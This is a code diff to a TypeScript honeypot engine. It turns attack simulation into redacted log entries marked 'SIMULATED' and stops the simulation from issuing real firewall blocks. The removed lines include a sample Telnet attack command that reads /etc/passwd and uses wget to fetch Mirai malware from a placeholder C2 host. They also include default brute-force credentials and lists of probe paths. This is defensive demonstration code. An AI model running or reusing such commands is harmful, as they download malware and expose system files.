@@ -41,7 +41,7 @@ export interface FirewallRule {
   reason: string;
   firewallTool: "iptables" | "ufw" | "ip-route" | "kernel-socket";
   commandExecuted: string;
-  executionStatus: "EXECUTED" | "CONTAINER_ENFORCED" | "ACTIVE" | "NOT_ENFORCED";
+  executionStatus: "EXECUTED" | "CONTAINER_ENFORCED" | "ACTIVE" | "NOT_ENFORCED" | "SIMULATED";
   bannedAt: string;
   packetsDropped: number;
   active: boolean;
@@ -395,13 +395,17 @@ export class HoneypotEngine {
   }
 
   public recordLog(entry: Omit<HoneypotLogEntry, "id" | "timestamp" | "rawTimestamp">): HoneypotLogEntry {
+    const redact = (value?: string) => value?.replace(/(pass(?:word)?[=:\s]+)[^\s|]+/gi, "$1[REDACTED]");
     const fullEntry: HoneypotLogEntry = {
       ...entry,
+      credentials: entry.credentials ? { username: entry.credentials.username?.slice(0, 128), password: entry.credentials.password ? "[REDACTED]" : undefined } : undefined,
+      payload: redact(entry.payload),
+      command: redact(entry.command),
       id: `hp_log_${Date.now()}_${Math.random().toString(36).substring(2, 7)}`,
       timestamp: new Date().toLocaleTimeString(),
       rawTimestamp: Date.now(),
       source: entry.source ?? "LIVE"
-    };
+    };;
 
     this.logs.unshift(fullEntry);
     if (this.logs.length > 200) {
@@ -819,112 +823,32 @@ export class HoneypotEngine {
   // -------------------------------------------------------------
   public async simulateAttack(scenario: {
     type: "ssh" | "telnet" | "web" | "satcom";
-    ip?: string;
-    username?: string;
-    password?: string;
-    command?: string;
+    ip?: string; username?: string; password?: string; command?: string;
   }) {
-    const randomIps = [
-      "198.51.100.42",
-      "203.0.113.88",
-      "185.190.140.23",
-      "91.240.118.66",
-      "194.26.29.199",
-      "45.154.255.101"
-    ];
-    const targetIp = scenario.ip || randomIps[Math.floor(Math.random() * randomIps.length)];
-
+    if (!scenario || !["ssh", "telnet", "web", "satcom"].includes(scenario.type)) throw new Error("Unsupported simulation scenario.");
+    const randomIps = ["198.51.100.42", "203.0.113.88", "192.0.2.23", "198.51.100.66", "203.0.113.199", "192.0.2.101"];
+    const targetIp = scenario.ip ? sanitizeIp(scenario.ip) : randomIps[Math.floor(Math.random() * randomIps.length)];
+    const user = (scenario.username || "demo-user").slice(0, 128);
+    const command = (scenario.command || "simulated command").slice(0, 512);
+    const simulatedRule = (tool: FirewallRule["firewallTool"], reason: string): FirewallRule => ({
+      id: `sim_${Date.now()}`, ip: targetIp, reason, firewallTool: tool,
+      commandExecuted: "SIMULATION ONLY — no host firewall command executed",
+      executionStatus: "SIMULATED", bannedAt: new Date().toLocaleTimeString(),
+      packetsDropped: 0, active: false
+    });
     if (scenario.type === "ssh") {
-      const user = scenario.username || "root";
-      const pass = scenario.password || "admin1234!";
-
-      const rule = await this.firewall.blockIp(
-        targetIp,
-        `SSH Brute-Force on Port 2222 (User: '${user}')`,
-        "iptables"
-      );
-
-      return this.recordLog({
-        service: "SSH",
-        port: 2222,
-        sourceIp: targetIp,
-        sourcePort: Math.floor(Math.random() * 20000) + 40000,
-        action: `SSH Key Exchange & Password Brute-force Probe ('${user}')`,
-        credentials: { username: user, password: pass },
-        payload: `SSH-2.0-libssh_0.8.4 | Auth Attempt: ${user}:${pass} (Brute-Force Vector)`,
-        blocked: true,
-        firewallRule: rule.commandExecuted,
-        severity: "CRITICAL"
-      });
+      const rule = simulatedRule("iptables", "Simulated SSH authentication probe");
+      return this.recordLog({ service: "SSH", port: this.sshPort, sourceIp: targetIp, action: `Simulated SSH authentication probe for ${user}`, credentials: { username: user, password: scenario.password ? "[REDACTED]" : undefined }, payload: `Simulated SSH auth attempt for ${user}; password [REDACTED]`, blocked: false, source: "SIMULATION", executionStatus: "SIMULATED", firewallRule: rule.commandExecuted, severity: "CRITICAL" });
     }
-
     if (scenario.type === "telnet") {
-      const user = scenario.username || "cisco";
-      const pass = scenario.password || "cisco123";
-      const cmd = scenario.command || "show running-config; cat /etc/passwd; wget http://c2.botnet.cc/mirai.arm7";
-
-      const rule = await this.firewall.blockIp(
-        targetIp,
-        `Telnet Shell & Command Injection on Port 2323 ('${cmd.slice(0, 35)}')`,
-        "ufw"
-      );
-
-      return this.recordLog({
-        service: "TELNET",
-        port: 2323,
-        sourceIp: targetIp,
-        sourcePort: Math.floor(Math.random() * 20000) + 40000,
-        action: `Telnet Shell Hijack & Command Sequence Intercepted`,
-        credentials: { username: user, password: pass },
-        command: cmd,
-        payload: `Telnet Session on :2323 | CMD: ${cmd}`,
-        blocked: true,
-        firewallRule: rule.commandExecuted,
-        severity: "CRITICAL"
-      });
+      const rule = simulatedRule("ufw", "Simulated Telnet command probe");
+      return this.recordLog({ service: "TELNET", port: this.telnetPort, sourceIp: targetIp, action: `Simulated Telnet command probe for ${user}`, credentials: { username: user, password: scenario.password ? "[REDACTED]" : undefined }, command, payload: `Simulated Telnet command: ${command}`, blocked: false, source: "SIMULATION", executionStatus: "SIMULATED", firewallRule: rule.commandExecuted, severity: "CRITICAL" });
     }
-
     if (scenario.type === "web") {
-      const paths = ["/.env", "/wp-login.php", "/api/v1/debug", "/actuator/env"];
-      const chosenPath = scenario.command || paths[Math.floor(Math.random() * paths.length)];
-
-      const rule = await this.firewall.blockIp(
-        targetIp,
-        `Web Honeytoken Exfiltration: '${chosenPath}'`,
-        "iptables"
-      );
-
-      return this.recordLog({
-        service: "WEB",
-        port: 3000,
-        sourceIp: targetIp,
-        action: `HTTP GET ${chosenPath} - Malicious Crawler Decoy Triggered`,
-        payload: `GET ${chosenPath} HTTP/1.1 | User-Agent: Mozilla/5.0 (Hydra-Recon-PQC)`,
-        blocked: true,
-        firewallRule: rule.commandExecuted,
-        severity: "CRITICAL"
-      });
+      const rule = simulatedRule("iptables", "Simulated web honeypot probe");
+      return this.recordLog({ service: "WEB", port: 3000, sourceIp: targetIp, action: `Simulated HTTP request ${command}`, payload: `SIMULATED GET ${command}`, blocked: false, source: "SIMULATION", executionStatus: "SIMULATED", firewallRule: rule.commandExecuted, severity: "WARN" });
     }
-
-    if (scenario.type === "satcom") {
-      const cmd = scenario.command || "SET_UPLINK_GAIN 14.0dB [STIA_OVERRIDE]";
-      const rule = await this.firewall.blockIp(
-        targetIp,
-        `SatCom Teleport Unauthorized Modbus Command Injection`,
-        "ip-route"
-      );
-
-      return this.recordLog({
-        service: "SATCOM",
-        port: 2323,
-        sourceIp: targetIp,
-        action: `Telstar 11N Telemetry Link Intercept: Spoofed Uplink Gain Request`,
-        command: cmd,
-        payload: `IPoS SatCom Channel | Target: Ottawa Teleport [45.34011, -75.63116]`,
-        blocked: true,
-        firewallRule: rule.commandExecuted,
-        severity: "CRITICAL"
-      });
-    }
+    const rule = simulatedRule("ip-route", "Simulated SatCom telemetry probe");
+    return this.recordLog({ service: "SATCOM", port: 2323, sourceIp: targetIp, action: "Simulated SatCom telemetry probe", command, payload: "SIMULATED SatCom event", blocked: false, source: "SIMULATION", executionStatus: "SIMULATED", firewallRule: rule.commandExecuted, severity: "WARN" });
   }
 }
